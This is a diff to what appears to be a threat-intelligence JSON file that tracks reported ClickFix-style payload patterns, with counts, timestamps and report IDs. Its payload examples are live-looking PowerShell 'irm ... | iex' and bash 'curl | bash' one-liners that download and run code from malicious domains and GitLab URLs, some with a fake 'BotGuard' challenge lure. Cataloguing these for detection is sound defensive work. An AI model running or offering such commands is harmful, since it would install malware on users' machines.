@@ -471,10 +471,10 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 34,
-    "ReportCount": 34,
+    "DistinctPayloadCount": 35,
+    "ReportCount": 35,
     "FirstSeen": "2026-12-07T23:05:25.432000+00:00",
-    "LastSeen": "2026-12-11T23:13:18.182000+00:00",
+    "LastSeen": "2026-12-14T11:53:41.400000+00:00",
     "ReportIds": [
       "cmxdvp2sz023i0oml1yuppxyx",
       "cmxdxofmm02oy0oml2q3wlwd4",
@@ -509,7 +509,8 @@
       "cmxj0s72n05pz0omlynjam8gy",
       "cmxj2j63305sq0omlor386fob",
       "cmxjdsy7h05wg0omlh1n8rv29",
-      "cmxjlqmb806mz0omljuod1xy7"
+      "cmxjlqmb806mz0omljuod1xy7",
+      "cmxn7s6ow0k2w0omlgvqpq2rk"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/0d6ec48693e31c4b'|iex;",
@@ -518,6 +519,7 @@
       "irm 'browse-gh-codes.beer/d7f2bee03e158876'|iex;",
       "irm 'browse-gh-codes.beer/e0c1a73f8dde3c08'|iex;",
       "irm 'browse-gh-codes.beer/f1be91a6fe5d90c2'|iex;",
+      "irm 'browser.older-codes.beer/156d4e1d311f10d9'|iex;",
       "irm 'cloflare-codes.beer/004892a6fb86ea72'|iex;",
       "irm 'cloflare-codes.beer/2907132a4c3911dc'|iex;",
       "irm 'cloflare-codes.beer/2e229d5148cdda2f'|iex;",
@@ -714,10 +716,10 @@
   },
   {
     "Pattern": "IRM <URL> | IEX",
-    "DistinctPayloadCount": 4,
-    "ReportCount": 37,
+    "DistinctPayloadCount": 5,
+    "ReportCount": 52,
     "FirstSeen": "2026-12-07T15:08:25.151000+00:00",
-    "LastSeen": "2026-12-13T08:01:59.493000+00:00",
+    "LastSeen": "2026-12-14T11:59:53.088000+00:00",
     "ReportIds": [
       "cmxdenn9z000h0omlqqwybw3a",
       "cmxdepkj8003l0omly20noegb",
@@ -755,12 +757,28 @@
       "cmxhyy3vy028j0oml8y0tif1l",
       "cmxjdu4iw05x80omliivk9zpa",
       "cmxljodt307wj0omlmlt9gqj7",
-      "cmxlk2d80080g0omlanun9nvz"
+      "cmxlk2d80080g0omlanun9nvz",
+      "cmxn797z40ixd0omlu5lnxfec",
+      "cmxn7a02f0j010omlbjzbvzw5",
+      "cmxn7arhb0j2n0omlgvpu7ctc",
+      "cmxn7bhn80j3u0omlffu1xeyu",
+      "cmxn7bl3d0j440omljmmv8qaw",
+      "cmxn7ffb90j8u0omlv3ags2gu",
+      "cmxn7g5mb0jdp0omlvz47wb0x",
+      "cmxn7grfm0jey0omlune5k2na",
+      "cmxn7jfzl0jmp0omlzmpru09p",
+      "cmxn7k8re0jqo0omlerigv0q3",
+      "cmxn7vxgd0kcn0omlohe38k06",
+      "cmxn7x17x0kfy0oml3umrxmjn",
+      "cmxn7yrje0klp0oml2y0t8mnn",
+      "cmxn7zhw90kn60omljud1yc9c",
+      "cmxn805h30ko30omlvyg08bhc"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/ImmOdest-56ZF6F/b53d418e-edd8-4ba0-8323-66c09d3634fe/-/raw/main/701-c6116c93b4f3 | IEX",
       "IRM gitlab[.]com/be1c-3b11c244d2b2/c51-4347-a849-277d05af17c/-/raw/main/42d3-a28c-7c2cd855807e | IEX",
       "IRM gitlab[.]com/dryion515/d837-7a1b-4e39-8944-9dd2ba91e1bd/-/raw/main/e4ac-5c3d-409c-8341-3b8d72961932 | IEX",
+      "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
       "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX"
     ]
   },
@@ -1013,6 +1031,19 @@
     ],
     "PayloadExamples": [
       "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'tyqkr10q[.]hurricanewoodwork[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
+    ]
+  },
+  {
+    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'ycff8or0.mdswpa.org.uk/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-14T11:43:20.762000+00:00",
+    "LastSeen": "2026-12-14T11:43:20.762000+00:00",
+    "ReportIds": [
+      "cmxn7evt80j880oml4v6vu3a8"
+    ],
+    "PayloadExamples": [
+      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'ycff8or0[.]mdswpa[.]org[.]uk/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
     ]
   },
   {
